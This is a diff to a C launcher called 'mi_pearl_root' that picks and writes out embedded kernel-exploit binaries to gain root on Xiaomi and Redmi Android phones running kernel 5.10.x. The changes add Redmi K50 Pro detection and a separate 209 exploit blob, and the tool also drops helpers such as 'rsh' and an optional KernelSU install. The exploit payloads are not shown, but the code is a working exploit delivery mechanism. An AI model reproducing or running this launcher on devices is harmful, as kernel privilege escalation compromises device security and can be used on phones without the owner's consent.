@@ -13,6 +13,7 @@
 #include <stdlib.h>
 #include <string.h>
 #include <strings.h>
+#include <sys/system_properties.h>
 #include <sys/stat.h>
 #include <sys/types.h>
 #include <sys/utsname.h>
@@ -24,7 +25,8 @@
 extern const unsigned char b136_start[], b136_end[];
 extern const unsigned char b168_start[], b168_end[];
 extern const unsigned char b198_start[], b198_end[];
-extern const unsigned char b209_start[], b209_end[];
+extern const unsigned char b209p_start[], b209p_end[];
+extern const unsigned char b209k_start[], b209k_end[];
 extern const unsigned char b226_start[], b226_end[];
 extern const unsigned char b236_start[], b236_end[];
 extern const unsigned char brsh_start[], brsh_end[];
@@ -34,6 +36,22 @@ extern const unsigned char bksud_start[], bksud_end[];
 extern const unsigned char bapk_start[], bapk_end[];
 
 #define BLOB(sym, lenp) do { *(lenp) = (unsigned)(sym##_end - sym##_start); } while (0)
+
+static int is_k50pro(void)
+{
+    char dev[PROP_VALUE_MAX + 1];
+    char model[PROP_VALUE_MAX + 1];
+
+    memset(dev, 0, sizeof(dev));
+    memset(model, 0, sizeof(model));
+    __system_property_get("ro.product.device", dev);
+    __system_property_get("ro.product.model", model);
+
+    /* Redmi K50 Pro = matisse (22011211C) */
+    if (!strcasecmp(dev, "matisse")) return 1;
+    if (!strcasecmp(model, "22011211C")) return 1;
+    return 0;
+}
 
 static int write_file(const char *path, const unsigned char *data,
                       unsigned int len, mode_t mode)
@@ -60,7 +78,9 @@ static int detect_target(void)
     p = strstr(u.release, "5.10.");
     if (!p) return 0;
     int v = atoi(p + 5);
-    if (v == 136 || v == 168 || v == 198 || v == 209 || v == 226 || v == 236)
+    if (v == 209)
+        return is_k50pro() ? 2090 : 209;
+    if (v == 136 || v == 168 || v == 198 || v == 226 || v == 236)
         return v;
     return 0;
 }
@@ -73,8 +93,9 @@ static int su_works(void)
 
 static void usage(void)
 {
-    puts("usage: mi_pearl_root [--v 136|168|198|209|226|236] [ksu]");
-    puts("  209 covers both Android 14 and Android 15 builds of kernel 5.10.209");
+    puts("usage: mi_pearl_root [--v 136|168|198|209|209k|226|236] [ksu]");
+    puts("  209 = kernel 5.10.209 (automatic: matisse/K50 Pro -> K50 Pro blob, else pearl blob)");
+    puts("  209k = force the Redmi K50 Pro (matisse) 209 exploit");
     puts("  ksu: also install/late-load KernelSU (needs the KSU app once, SuCompat on)");
 }
 
@@ -94,6 +115,9 @@ int main(int argc, char **argv)
                 continue;
             }
             target = atoi(argv[++i]);
+        } else if (!strcasecmp(a, "209k") || !strcasecmp(a, "k50") ||
+                   !strcasecmp(a, "k50pro") || !strcasecmp(a, "matisse")) {
+            target = 2090;
         } else if (!strcasecmp(a, "ksu") || !strcmp(a, "--ksu")) {
             want_ksu = 1;
         } else if (!strcmp(a, "-h") || !strcmp(a, "--help")) {
@@ -109,8 +133,10 @@ int main(int argc, char **argv)
 
 
     if (!target) target = detect_target();
+    if (target == 209 && is_k50pro())
+        target = 2090;
     if (!target) {
-        puts("[-] cannot detect kernel target, use --v 136|168|198|209|226|236");
+        puts("[-] cannot detect kernel target, use --v 136|168|198|209|209k|226|236");
         return 4;
     }
 
@@ -118,7 +144,8 @@ int main(int argc, char **argv)
     case 136: exe = b136_start; BLOB(b136, &exe_len); break;
     case 168: exe = b168_start; BLOB(b168, &exe_len); break;
     case 198: exe = b198_start; BLOB(b198, &exe_len); break;
-    case 209: exe = b209_start; BLOB(b209, &exe_len); break;
+    case 209: exe = b209p_start; BLOB(b209p, &exe_len); break;
+    case 2090: exe = b209k_start; BLOB(b209k, &exe_len); break;
     case 226: exe = b226_start; BLOB(b226, &exe_len); break;
     case 236: exe = b236_start; BLOB(b236, &exe_len); break;
     default:
@@ -126,7 +153,11 @@ int main(int argc, char **argv)
         return 4;
     }
 
-    printf("[*] pearl root: target=%d%s\n", target, want_ksu ? " + KernelSU" : "");
+    if (target == 2090)
+        printf("[*] MTK root: target=209 (Redmi K50 Pro / matisse blob)%s\n",
+               want_ksu ? " + KernelSU" : "");
+    else
+        printf("[*] MTK root: target=%d%s\n", target, want_ksu ? " + KernelSU" : "");
 
     if (write_file(D "/.pearl_target", exe, exe_len, 0755) != 0 ||
         write_file(D "/rsh", brsh_start, (unsigned)(brsh_end - brsh_start), 0755) != 0 ||
